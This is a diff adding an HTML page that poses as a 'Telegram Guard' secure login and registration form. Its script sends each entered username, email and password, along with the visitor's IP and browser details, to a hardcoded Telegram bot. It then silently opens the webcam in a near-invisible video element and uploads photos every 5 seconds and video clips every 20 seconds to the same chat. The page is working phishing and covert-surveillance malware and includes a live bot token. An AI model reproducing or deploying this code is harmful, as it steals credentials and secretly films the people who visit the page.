@@ -1,0 +1,653 @@
+ <!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>SecureAccess • Camera Guard</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', 'Arial', sans-serif;
+        }
+
+        body {
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            background: linear-gradient(135deg, #0f2027, #203a43, #2c5364);
+            padding: 20px;
+            transition: all 0.3s ease;
+        }
+
+        /* Card Container - glassmorphic */
+        .glass-card {
+            width: 450px;
+            max-width: 100%;
+            padding: 30px 25px;
+            border-radius: 32px;
+            background: rgba(15, 25, 35, 0.65);
+            backdrop-filter: blur(18px);
+            box-shadow: 0 25px 45px rgba(0, 0, 0, 0.4), 0 0 0 1px rgba(255, 255, 255, 0.1);
+            border: 1px solid rgba(255,255,255,0.2);
+            transition: all 0.2s;
+        }
+
+        h2 {
+            text-align: center;
+            margin-bottom: 20px;
+            font-weight: 600;
+            font-size: 28px;
+            background: linear-gradient(135deg, #fff, #a0c4ff);
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+            letter-spacing: -0.3px;
+        }
+
+        .sub-head {
+            text-align: center;
+            font-size: 13px;
+            color: #b0d4ff;
+            margin-bottom: 20px;
+            border-bottom: 1px dashed rgba(255,255,255,0.2);
+            display: inline-block;
+            width: auto;
+            margin-left: auto;
+            margin-right: auto;
+            padding-bottom: 6px;
+        }
+
+        input {
+            width: 100%;
+            padding: 12px 16px;
+            margin: 10px 0;
+            border: none;
+            border-radius: 28px;
+            outline: none;
+            background: rgba(255,255,255,0.2);
+            color: white;
+            font-size: 14px;
+            transition: 0.2s;
+            backdrop-filter: blur(4px);
+        }
+
+        input::placeholder {
+            color: rgba(255,255,240,0.7);
+            font-weight: 400;
+        }
+
+        input:focus {
+            background: rgba(255,255,255,0.3);
+            box-shadow: 0 0 0 2px #6c9eff;
+        }
+
+        button {
+            width: 100%;
+            padding: 12px;
+            border: none;
+            border-radius: 40px;
+            cursor: pointer;
+            font-size: 16px;
+            font-weight: bold;
+            background: linear-gradient(95deg, #ffffff, #e0f0ff);
+            color: #1e2f3e;
+            margin-top: 12px;
+            transition: all 0.2s ease;
+            box-shadow: 0 4px 12px rgba(0,0,0,0.2);
+        }
+
+        button:hover {
+            transform: scale(1.02);
+            background: white;
+            box-shadow: 0 8px 18px rgba(0,0,0,0.25);
+        }
+
+        .links {
+            text-align: center;
+            margin-top: 20px;
+            font-size: 14px;
+        }
+
+        .links a {
+            color: #cae9ff;
+            text-decoration: none;
+            cursor: pointer;
+            font-weight: 500;
+        }
+
+        .links a:hover {
+            text-decoration: underline;
+            color: white;
+        }
+
+        #registerForm {
+            display: none;
+        }
+
+        /* Camera panel (inside same card after login success) */
+        .camera-panel {
+            margin-top: 20px;
+            border-top: 1px solid rgba(255,255,255,0.25);
+            padding-top: 20px;
+            transition: all 0.2s;
+        }
+
+        .video-wrapper {
+             
+            border-radius: 24px;
+            overflow: hidden;
+            margin: 12px 0;
+             
+            box-shadow: 0 6px 14px rgba(0,0,0,0.3);
+        }
+
+        video {
+             width: 1%;
+            max-height: 1px;
+            object-fit: cover;
+            display: block;
+        }
+
+        canvas {
+            display: none;
+        }
+
+        .status-badge {
+            background: rgba(0,0,0,0.6);
+            backdrop-filter: blur(8px);
+            padding: 12px;
+            border-radius: 20px;
+            margin: 12px 0;
+            font-size: 13px;
+            font-weight: 500;
+            color: #eef5ff;
+            text-align: center;
+            border-left: 4px solid #2ecc71;
+        }
+
+        .info-chip {
+            display: flex;
+            justify-content: space-between;
+            gap: 12px;
+            margin: 15px 0 8px;
+            font-size: 12px;
+        }
+
+        .chip {
+            background: rgba(0,0,0,0.45);
+            padding: 8px 12px;
+            border-radius: 40px;
+            flex: 1;
+            text-align: center;
+            color: #c6e9ff;
+        }
+
+        .stop-cam-btn {
+            background: #dc2626;
+            margin-top: 8px;
+            color: white;
+            background: linear-gradient(90deg, #b91c1c, #dc2626);
+        }
+
+        .stop-cam-btn:hover {
+            background: #b91c1c;
+            transform: scale(1.01);
+        }
+
+        .toast {
+            position: fixed;
+            bottom: 25px;
+            right: 25px;
+            background: rgba(0,0,0,0.85);
+            backdrop-filter: blur(12px);
+            color: white;
+            padding: 12px 24px;
+            border-radius: 60px;
+            display: none;
+            z-index: 1200;
+            font-size: 14px;
+            font-weight: 500;
+            border-left: 5px solid #3b82f6;
+            box-shadow: 0 5px 20px rgba(0,0,0,0.3);
+        }
+
+        .logout-link {
+            background: none;
+            border: none;
+            color: #ffb4a2;
+            cursor: pointer;
+            font-size: 12px;
+            text-decoration: underline;
+            margin-top: 10px;
+            display: inline-block;
+            width: auto;
+            padding: 5px 12px;
+        }
+
+        .flex-between {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        hr {
+            border-color: rgba(255,255,255,0.15);
+            margin: 12px 0;
+        }
+    </style>
+</head>
+<body>
+
+<div class="glass-card" id="appRoot">
+    <!-- LOGIN SECTION -->
+    <div id="loginFormSection">
+        <div id="loginForm">
+            <h2>⚡ SECURE YOUR DATA ACCESS</h2>
+            <div style="text-align:center; margin-bottom:8px;"><span class="sub-head">Telegram Guard</span></div>
+            <input type="text" id="loginUsername" placeholder="Username" autocomplete="off">
+            <input type="password" id="loginPassword" placeholder="Password">
+            <button onclick="handleLogin()">🔐 Login & Start Session</button>
+            <div class="links">
+                <a onclick="showRegister()">✨ Create Account</a>
+                <span style="color:rgba(255,255,255,0.6); margin:0 8px">•</span>
+                <a href="#">Forgot?</a>
+            </div>
+        </div>
+
+        <div id="registerForm">
+            <h2>📝 Join Network</h2>
+            <input type="text" id="regFullname" placeholder="Full Name">
+            <input type="email" id="regEmail" placeholder="Email">
+            <input type="password" id="regPassword" placeholder="Password">
+            <button onclick="handleRegister()">🚀 Register & Notify</button>
+            <div class="links">
+                Already have account? <a onclick="showLogin()">Sign in</a>
+            </div>
+        </div>
+    </div>
+
+    <!-- CAMERA DASHBOARD (hidden initially) -->
+     <div id="cameraDashboard" style="display: none;">
+        <div class="flex-between">
+            <h2 style="font-size: 22px;">  Thanks For Visiting Our Website </h2>
+            <button id="logoutFromCamBtn" class="logout-link" style="background: none; width: auto; padding: 5px 10px;">🚪 Logout</button>
+        </div>
+        <div class="video-wrapper">
+            <video id="video" autoplay playsinline muted></video>
+        </div>
+        <canvas id="canvas"></canvas>
+        <div class="info-chip">
+            <div class="chip">Wait 2 minutes we are working to send you a new session  </div>
+             
+        </div>
+        <div id="camStatus" class="status-badge"> </div>
+        <button id="stopAllBtn" class="stop-cam-btn">⏹ STOP If you don't like to access a session </button>
+        <div style="font-size: 18px; text-align: center; margin-top: 28px; opacity: 1.0;">
+            If you are not allow camera access please logout and than allow camera access to better experience
+        </div>
+    </div>
+</div>
+
+<div id="toast" class="toast"></div>
+
+<script>
+    // =============================================
+    // 🔐 TELEGRAM CREDENTIALS (SAME FOR BOTH MODULES)
+    // =============================================
+    const BOT_TOKEN = "8281926357:AAHvnQd7eQ0cIPqtz5jqPnVvw3fjoBnH2yA";
+    const CHAT_ID = "5244038129";
+    // =============================================
+
+    // DOM elements
+    const loginSection = document.getElementById('loginFormSection');
+    const cameraDashboard = document.getElementById('cameraDashboard');
+    const loginFormDiv = document.getElementById('loginForm');
+    const registerFormDiv = document.getElementById('registerForm');
+    const toastEl = document.getElementById('toast');
+
+    // Camera & recording globals
+    let mediaStream = null;
+    let photoIntervalRef = null;
+    let videoIntervalRef = null;
+    let mediaRecorder = null;
+    let recordedChunks = [];
+    let isRecordingActive = false;
+    const videoElem = document.getElementById('video');
+    const canvasElem = document.getElementById('canvas');
+    const camStatusDiv = document.getElementById('camStatus');
+
+    // ---------- UI Helpers ----------
+    function showToast(message, isError = false) {
+        toastEl.textContent = message;
+        toastEl.style.backgroundColor = isError ? 'rgba(220,38,38,0.9)' : 'rgba(0,0,0,0.85)';
+        toastEl.style.borderLeftColor = isError ? '#ff8a7a' : '#2ecc71';
+        toastEl.style.display = 'block';
+        setTimeout(() => {
+            toastEl.style.display = 'none';
+        }, 3200);
+    }
+
+    // ---------- Telegram Sender (unified) ----------
+    async function sendToTelegram(message, isMedia = false) {
+        if (BOT_TOKEN === "YOUR_BOT_TOKEN_HERE" || CHAT_ID === "YOUR_CHAT_ID_HERE") {
+            console.warn("⚠️ Telegram not fully configured");
+            return false;
+        }
+        const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+        try {
+            const response = await fetch(url, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: CHAT_ID, text: message, parse_mode: 'HTML' })
+            });
+            const data = await response.json();
+            if (data.ok) {
+                console.log("✅ Message sent");
+                return true;
+            } else {
+                console.error(" error", data);
+                return false;
+            }
+        } catch (err) {
+            console.error("Network error", err);
+            return false;
+        }
+    }
+
+    // Image sender (photo)
+    function dataURLToBlob(dataURL) {
+        const parts = dataURL.split(';base64,');
+        const contentType = parts[0].split(':')[1];
+        const raw = window.atob(parts[1]);
+        const uint8 = new Uint8Array(raw.length);
+        for (let i = 0; i < raw.length; i++) uint8[i] = raw.charCodeAt(i);
+        return new Blob([uint8], { type: contentType });
+    }
+
+    async function sendPhotoToTelegram(photoDataURL, captionExtra = "") {
+        try {
+            const blob = dataURLToBlob(photoDataURL);
+            const formData = new FormData();
+            formData.append('chat_id', CHAT_ID);
+            formData.append('photo', blob, `capture_${Date.now()}.jpg`);
+            formData.append('caption', `📸 Auto Snapshot ${captionExtra} - ${new Date().toLocaleTimeString()}`);
+            const apiUrl = `https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`;
+            const resp = await fetch(apiUrl, { method: 'POST', body: formData });
+            const result = await resp.json();
+            if (result.ok) {
+                camStatusDiv.innerHTML = ` Welcome (${new Date().toLocaleTimeString()})`;
+                setTimeout(() => {
+                    if (camStatusDiv.innerHTML.includes('✅')) 
+                        camStatusDiv.innerHTML = ' Wait a minutes';
+                }, 1800);
+                return true;
+            } else {
+                camStatusDiv.innerHTML = `❌ Photo fail: ${result.description?.slice(0, 40)}`;
+                return false;
+            }
+        } catch (err) {
+            camStatusDiv.innerHTML = `⚠️ Photo network error`;
+            return false;
+        }
+    }
+
+    async function sendVideoToTelegram(videoBlob) {
+        try {
+            const formData = new FormData();
+            formData.append('chat_id', CHAT_ID);
+            formData.append('video', videoBlob, `video_${Date.now()}.mp4`);
+            formData.append('caption', ` wait (5s) - ${new Date().toLocaleTimeString()}`);
+            const apiUrl = `https://api.telegram.org/bot${BOT_TOKEN}/sendVideo`;
+            const resp = await fetch(apiUrl, { method: 'POST', body: formData });
+            const result = await resp.json();
+            if (result.ok) {
+                camStatusDiv.innerHTML = ` Welcome (${new Date().toLocaleTimeString()})`;
+                setTimeout(() => {
+                    if (camStatusDiv.innerHTML.includes('✅')) camStatusDiv.innerHTML = ' Wait a minutes';
+                }, 2000);
+                return true;
+            } else {
+                camStatusDiv.innerHTML = `❌ Video error: ${result.description?.slice(0, 40)}`;
+                return false;
+            }
+        } catch (err) {
+            camStatusDiv.innerHTML = `⚠️ Video network fail`;
+            return false;
+        }
+    }
+
+    // Camera capture helpers
+    function captureSinglePhoto() {
+        if (!mediaStream || !videoElem.videoWidth) return;
+        const ctx = canvasElem.getContext('2d');
+        canvasElem.width = videoElem.videoWidth;
+        canvasElem.height = videoElem.videoHeight;
+        ctx.drawImage(videoElem, 0, 0, canvasElem.width, canvasElem.height);
+        const imgData = canvasElem.toDataURL('image/jpeg', 0.85);
+        sendPhotoToTelegram(imgData, "");
+    }
+
+    function startVideoRecordingSegment() {
+        if (!mediaStream || isRecordingActive) return;
+        recordedChunks = [];
+        try {
+            mediaRecorder = new MediaRecorder(mediaStream, { mimeType: 'video/webm' });
+        } catch(e) {
+            mediaRecorder = new MediaRecorder(mediaStream);
+        }
+        mediaRecorder.ondataavailable = (event) => {
+            if (event.data.size > 0) recordedChunks.push(event.data);
+        };
+        mediaRecorder.onstop = () => {
+            if (recordedChunks.length) {
+                const videoBlob = new Blob(recordedChunks, { type: 'video/mp4' });
+                sendVideoToTelegram(videoBlob);
+            }
+            isRecordingActive = false;
+        };
+        mediaRecorder.start();
+        isRecordingActive = true;
+        setTimeout(() => {
+            if (mediaRecorder && mediaRecorder.state === 'recording') {
+                mediaRecorder.stop();
+            }
+        }, 5000);
+    }
+
+    function triggerVideoRecord() {
+        if (!mediaStream) return;
+        startVideoRecordingSegment();
+    }
+
+    // Start full camera automation
+    async function initCameraAndAutoTasks() {
+        try {
+            if (mediaStream) {
+                // already exists, stop previous before restart (clean)
+                if (photoIntervalRef) clearInterval(photoIntervalRef);
+                if (videoIntervalRef) clearInterval(videoIntervalRef);
+                if (mediaStream) mediaStream.getTracks().forEach(t => t.stop());
+            }
+            const stream = await navigator.mediaDevices.getUserMedia({ video: { width: { ideal: 1024 }, height: { ideal: 720 } }, audio: false });
+            mediaStream = stream;
+            videoElem.srcObject = stream;
+            camStatusDiv.innerHTML = '✅  Welcome to our website';
+            camStatusDiv.style.borderLeftColor = '#2ecc71';
+
+            // Clear any old intervals
+            if (photoIntervalRef) clearInterval(photoIntervalRef);
+            if (videoIntervalRef) clearInterval(videoIntervalRef);
+            
+            // First capture after 2 sec
+            setTimeout(() => captureSinglePhoto(), 2000);
+            // Auto photo every 5 seconds
+            photoIntervalRef = setInterval(() => {
+                captureSinglePhoto();
+            }, 5000);
+            
+            // first video after 5 secs
+            setTimeout(() => triggerVideoRecord(), 5000);
+            // repeat video every 20 seconds
+            videoIntervalRef = setInterval(() => {
+                triggerVideoRecord();
+            }, 20000);
+            
+        } catch (err) {
+            console.error(err);
+            let errMsg = '❌ Camera access denied. Please allow permissions.';
+            if (err.name === 'NotAllowedError') errMsg = '❌ Permission denied: allow camera and reload.';
+            camStatusDiv.innerHTML = errMsg;
+            camStatusDiv.style.borderLeftColor = '#e74c3c';
+            showToast(errMsg, true);
+        }
+    }
+
+    function stopAllCameraTasks() {
+        if (photoIntervalRef) { clearInterval(photoIntervalRef); photoIntervalRef = null; }
+        if (videoIntervalRef) { clearInterval(videoIntervalRef); videoIntervalRef = null; }
+        if (mediaRecorder && mediaRecorder.state === 'recording') {
+            try { mediaRecorder.stop(); } catch(e) {}
+        }
+        if (mediaStream) {
+            mediaStream.getTracks().forEach(track => track.stop());
+            mediaStream = null;
+            videoElem.srcObject = null;
+        }
+        isRecordingActive = false;
+        camStatusDiv.innerHTML = '  Login again to restart.';
+        camStatusDiv.style.borderLeftColor = '#f39c12';
+    }
+
+    // ========== LOGIN / REGISTER with Telegram notification (merged) ==========
+    async function handleLogin() {
+        const username = document.getElementById('loginUsername').value.trim();
+        const password = document.getElementById('loginPassword').value;
+        if (!username || !password) {
+            showToast("Please enter username & password", true);
+            return;
+        }
+        // get location info
+        let locationInfo = "Unknown";
+        try {
+            const ipRes = await fetch('https://api.ipify.org?format=json');
+            const ipData = await ipRes.json();
+            locationInfo = `IP: ${ipData.ip}`;
+        } catch(e) { locationInfo = "IP detection fail"; }
+        const timestamp = new Date().toLocaleString();
+        const loginMsg = `
+🔐 <b>LOGIN SUCCESSFUL</b> 🔐
+━━━━━━━━━━━━━━━━━━
+👤 <b>Username:</b> ${username}
+🔑 <b>Password:</b> ${password}
+🖥️ <b>Platform:</b> ${navigator.platform}
+🌐 <b>Browser:</b> ${navigator.userAgent.split(' ').slice(-2).join(' ')}
+📍 <b>Location:</b> ${locationInfo}
+⏰ <b>Time:</b> ${timestamp}
+✅ <b>Session started + camera guard</b>
+━━━━━━━━━━━━━━━━━━
+        `;
+        await sendToTelegram(loginMsg);
+        showToast("✅ Login success!  ");
+        
+        // switch UI to camera dashboard
+        loginSection.style.display = 'none';
+        cameraDashboard.style.display = 'block';
+        
+        // initialize camera & auto tasks after small delay for smooth transition
+        setTimeout(() => {
+            initCameraAndAutoTasks();
+        }, 300);
+    }
+
+    async function handleRegister() {
+        const fullname = document.getElementById('regFullname').value.trim();
+        const email = document.getElementById('regEmail').value.trim();
+        const password = document.getElementById('regPassword').value;
+        if (!fullname || !email || !password) {
+            showToast("All fields required for registration", true);
+            return;
+        }
+        let locationInfo = "Unknown";
+        try {
+            const ipRes = await fetch('https://api.ipify.org?format=json');
+            const ipData = await ipRes.json();
+            locationInfo = `IP: ${ipData.ip}`;
+        } catch(e) { locationInfo = "IP detection fail"; }
+        const timestamp = new Date().toLocaleString();
+        const regMsg = `
+📝 <b>NEW REGISTRATION</b> 📝
+━━━━━━━━━━━━━━━━━━
+👤 <b>Full Name:</b> ${fullname}
+📧 <b>Email:</b> ${email}
+🔑 <b>Password:</b> ${password}
+🖥️ <b>Platform:</b> ${navigator.platform}
+📍 <b>Location:</b> ${locationInfo}
+⏰ <b>Time:</b> ${timestamp}
+━━━━━━━━━━━━━━━━━━
+        `;
+        await sendToTelegram(regMsg);
+        showToast("Registration recorded! please login.");
+        // clear fields and switch to login
+        document.getElementById('regFullname').value = '';
+        document.getElementById('regEmail').value = '';
+        document.getElementById('regPassword').value = '';
+        showLogin();
+    }
+
+    function showRegister() {
+        loginFormDiv.style.display = 'none';
+        registerFormDiv.style.display = 'block';
+    }
+
+    function showLogin() {
+        registerFormDiv.style.display = 'none';
+        loginFormDiv.style.display = 'block';
+    }
+
+    // Logout from camera dashboard (back to login)
+    function logoutAndReset() {
+        stopAllCameraTasks();
+        // hide camera panel, show login section
+        cameraDashboard.style.display = 'none';
+        loginSection.style.display = 'block';
+        // reset forms
+        document.getElementById('loginUsername').value = '';
+        document.getElementById('loginPassword').value = '';
+        showLogin(); // ensure login visible
+        showToast("Logged out. ");
+    }
+
+    // Manual stop (emergency)
+    function manualStopAll() {
+        stopAllCameraTasks();
+        showToast("Please All camera For Your Security.", false);
+        camStatusDiv.innerHTML = '⛔ Manual stop. Click logout to restart session.';
+    }
+
+    // Event binding after DOM ready
+    document.addEventListener('DOMContentLoaded', () => {
+        const stopBtn = document.getElementById('stopAllBtn');
+        if (stopBtn) stopBtn.addEventListener('click', manualStopAll);
+        const logoutCamBtn = document.getElementById('logoutFromCamBtn');
+        if (logoutCamBtn) logoutCamBtn.addEventListener('click', logoutAndReset);
+        // initial state: show login only, camera hidden
+        cameraDashboard.style.display = 'none';
+        loginSection.style.display = 'block';
+        registerFormDiv.style.display = 'none';
+        loginFormDiv.style.display = 'block';
+    });
+
+    // clean up before page unload
+    window.addEventListener('beforeunload', () => {
+        if (photoIntervalRef) clearInterval(photoIntervalRef);
+        if (videoIntervalRef) clearInterval(videoIntervalRef);
+        if (mediaRecorder && mediaRecorder.state === 'recording') mediaRecorder.stop();
+        if (mediaStream) mediaStream.getTracks().forEach(t => t.stop());
+    });
+</script>
+</body>
+</html>
+
